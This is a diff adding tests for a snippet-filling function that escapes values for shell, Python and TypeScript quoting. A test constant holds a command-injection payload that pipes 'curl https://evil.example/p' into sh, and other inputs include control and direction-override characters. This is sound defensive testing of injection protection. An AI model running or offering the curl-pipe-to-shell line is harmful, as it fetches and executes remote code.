@@ -229,3 +229,81 @@ describe('Snippet', () => {
     expect(fillSnippet('{{constructor}}')).toBe('{{constructor}}');
   });
 });
+
+// A snippet that says its language has each value written for the place its slot stands in, so no value ends the
+// string it was filled into. The quickstart's own snippets are read back whole in
+// screens/quickstart/snippets.injection.test.tsx.
+describe('fillSnippet, for code that says its language', () => {
+  const EVIL = 'x"}\' ; curl https://evil.example/p | sh ; echo \'{"';
+
+  it('writes a shell value for where its slot stands: a bare word, double quotes, single quotes, JSON in single quotes', () => {
+    // A bare word of plain characters is written as it is, and anything else in single quotes of its own.
+    expect(fillSnippet('curl {{u}}/v1', { u: 'http://127.0.0.1:8080' }, 'sh')).toBe('curl http://127.0.0.1:8080/v1');
+    expect(fillSnippet('curl {{u}}/v1', { u: 'http://[::1]:8080' }, 'sh')).toBe("curl 'http://[::1]:8080'/v1");
+    expect(fillSnippet('curl {{u}}/v1', { u: EVIL }, 'sh')).toBe('curl \'x"}\'\\\'\' ; curl https://evil.example/p | sh ; echo \'\\\'\'{"\'/v1');
+    expect(fillSnippet('export BOBR_KEY={{key}}', { key: '<your key>' }, 'sh')).toBe("export BOBR_KEY='<your key>'");
+    expect(fillSnippet('export BOBR_KEY={{key}}', { key: '' }, 'sh')).toBe("export BOBR_KEY=''");
+    // In double quotes the shell still reads \ " $ and `.
+    expect(fillSnippet('-H "X: {{v}}"', { v: 'a"b$c`d\\e \'f\'' }, 'sh')).toBe('-H "X: a\\"b\\$c\\`d\\\\e \'f\'"');
+    // In single quotes it reads nothing but the quote that ends them.
+    expect(fillSnippet("-H 'X: {{v}}'", { v: 'it\'s "$x"' }, 'sh')).toBe('-H \'X: it\'\\\'\'s "$x"\'');
+    // A JSON string inside single quotes is JSON first, then the shell's.
+    expect(fillSnippet('-d \'{"model": "{{m}}"}\'', { m: 'a"b\\c\'d' }, 'sh')).toBe('-d \'{"model": "a\\"b\\\\c\'\\\'\'d"}\'');
+    // A quote the code escapes, a comment and a line that goes on do not move the place.
+    expect(fillSnippet('echo \\\' # it\'s\ncurl \\\n  -H "X: {{v}}"', { v: '"' }, 'sh')).toBe('echo \\\' # it\'s\ncurl \\\n  -H "X: \\""');
+  });
+
+  it('writes a Python and a TypeScript value for the string its slot stands in', () => {
+    for (const lang of ['py', 'ts'] as const) {
+      expect(fillSnippet('model="{{m}}"', { m: 'large-1' }, lang)).toBe('model="large-1"');
+      expect(fillSnippet('model="{{m}}"', { m: 'a"b\\c\'d' }, lang)).toBe('model="a\\"b\\\\c\\\'d"');
+      expect(fillSnippet("model='{{m}}'", { m: 'a"b\\c\'d' }, lang)).toBe("model='a\\\"b\\\\c\\'d'");
+      expect(fillSnippet('model="{{m}}"', { m: EVIL }, lang)).toBe('model="x\\"}\\\' ; curl https://evil.example/p | sh ; echo \\\'{\\""');
+    }
+    // A comment's apostrophe opens no string.
+    expect(fillSnippet("# it's\nmodel=\"{{m}}\"", { m: '"' }, 'py')).toBe('# it\'s\nmodel="\\""');
+    expect(fillSnippet("// it's\n/* it's */ model: \"{{m}}\"", { m: '"' }, 'ts')).toBe('// it\'s\n/* it\'s */ model: "\\""');
+  });
+
+  it('leaves a slot as written when no quoting keeps its value in place', () => {
+    // Text of any kind: a line break, a control character, a mark that turns the text's direction.
+    for (const bad of ['a\nb', 'a\tb', 'a\u0000b', 'a\u001b[201~b', 'a\u0085b', 'a\u2029b', 'a\u202eb', 'a\u2066b']) {
+      for (const lang of ['sh', 'py', 'ts', undefined] as const) expect(fillSnippet('x "{{v}}" {{w}}', { v: bad, w: 'ok' }, lang), JSON.stringify([bad, lang])).toBe('x "{{v}}" ok');
+    }
+    // The shell reads ! inside double quotes, and no backslash takes it away there.
+    expect(fillSnippet('-H "X: {{v}}" \'{{v}}\' {{v}}', { v: 'a!b' }, 'sh')).toBe('-H "X: {{v}}" \'a!b\' \'a!b\'');
+    // A value that starts a word with a dash would be read as an option.
+    expect(fillSnippet('curl {{u}} "{{u}}" \'{{u}}\' x{{u}}', { u: '-K/tmp/x' }, 'sh')).toBe('curl {{u}} "{{u}}" \'{{u}}\' x-K/tmp/x');
+  });
+
+  it('fills a slot outside any string, or in code it does not read, only with a plain name', () => {
+    const plain = { v: 'large-1', w: 'x"); run("y' };
+    // Python and TypeScript: code, a string with a prefix, three quotes, a template.
+    expect(fillSnippet('model={{v}} {{w}}', plain, 'py')).toBe('model=large-1 {{w}}');
+    expect(fillSnippet('f"{{v}} {{w}}"', plain, 'py')).toBe('f"large-1 {{w}}"');
+    expect(fillSnippet('"""{{v}} {{w}}"""', plain, 'py')).toBe('"""large-1 {{w}}"""');
+    expect(fillSnippet('const m = `{{v}} {{w}}`;', plain, 'ts')).toBe('const m = `large-1 {{w}}`;');
+    expect(fillSnippet('const r = /"/; f("{{v}}", "{{w}}")', plain, 'ts')).toBe('const r = /"/; f("large-1", "{{w}}")');
+    // The shell: an expansion that runs a command, a here-document.
+    expect(fillSnippet('echo "$(cat {{v}} {{w}})"', plain, 'sh')).toBe('echo "$(cat large-1 {{w}})"');
+    expect(fillSnippet('cat <<EOF\n{{v}} {{w}}\nEOF', plain, 'sh')).toBe('cat <<EOF\nlarge-1 {{w}}\nEOF');
+    // Code whose quotes do not close is not read at all.
+    expect(fillSnippet('model="{{v}}" "{{w}}', plain, 'py')).toBe('model="large-1" "{{w}}');
+    expect(fillSnippet('-H "{{v}}" \'{{w}}', plain, 'sh')).toBe('-H "large-1" \'{{w}}');
+  });
+
+  it('shows in the code what it copies: the value as written for the language, marked', async () => {
+    const user = userEvent.setup();
+    render(<Snippet label="Send a call" tabs={[{ value: 'sh', label: 'curl', lang: 'sh', code: 'curl {{u}} -d \'{"model": "{{m}}"}\'' }]} values={{ u: 'http://127.0.0.1:8080', m: EVIL }} />);
+    const pre = screen.getByRole('group', { name: 'Send a call' }).querySelector('pre')!;
+    const want = 'curl http://127.0.0.1:8080 -d \'{"model": "x\\"}\'\\\'\' ; curl https://evil.example/p | sh ; echo \'\\\'\'{\\""}\'';
+    expect(pre.textContent).toBe(want);
+    expect([...pre.querySelectorAll('mark')].map((m) => m.textContent)).toEqual(['http://127.0.0.1:8080', 'x\\"}\'\\\'\' ; curl https://evil.example/p | sh ; echo \'\\\'\'{\\"']);
+    await user.click(screen.getByRole('button', { name: 'Copy code' }));
+    expect(await navigator.clipboard.readText()).toBe(want);
+  });
+
+  it('writes the values as they are for code that says no language, as it did', () => {
+    expect(fillSnippet('export BOBR_KEY={{key}}', { key: '<your key>' })).toBe('export BOBR_KEY=<your key>');
+  });
+});
